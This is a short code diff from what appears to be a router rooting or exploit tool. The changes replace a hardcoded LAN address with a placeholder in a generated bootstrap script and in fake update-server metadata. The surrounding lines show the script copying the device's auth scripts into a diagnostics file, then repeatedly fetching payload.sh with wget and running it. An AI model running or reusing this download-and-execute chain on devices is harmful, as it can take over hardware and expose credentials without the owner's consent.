@@ -121,7 +121,7 @@ def build_bootstrap(tag):
         "{ echo %s:$1:$2;cat /usr/bin/*auth*.sh; }>/userdisk/diag/%s.txt 2>&1\n"
         "i=0\n"
         "while [ $i -lt 40 ]; do\n"
-        "wget -qO /tmp/p.sh http://192.168.137.1/payload.sh&&break\n"
+        "wget -qO /tmp/p.sh http://<LAN_IP>/payload.sh&&break\n"
         "i=$((i+1));sleep 2\n"
         "done\n"
         "sh /tmp/p.sh %s\n"
@@ -204,7 +204,7 @@ def hashes_and_metadata():
                 whole_md5.update(data)
                 whole_sha256.update(data)
             segment["md5"] = digest.hexdigest()
-    url = "http://192.168.137.1:14514/" + os.path.basename(OUTPUT)
+    url = "http://<LAN_IP>:14514/" + os.path.basename(OUTPUT)
     metadata = {
         "status": 1000,
         "msg": "success",
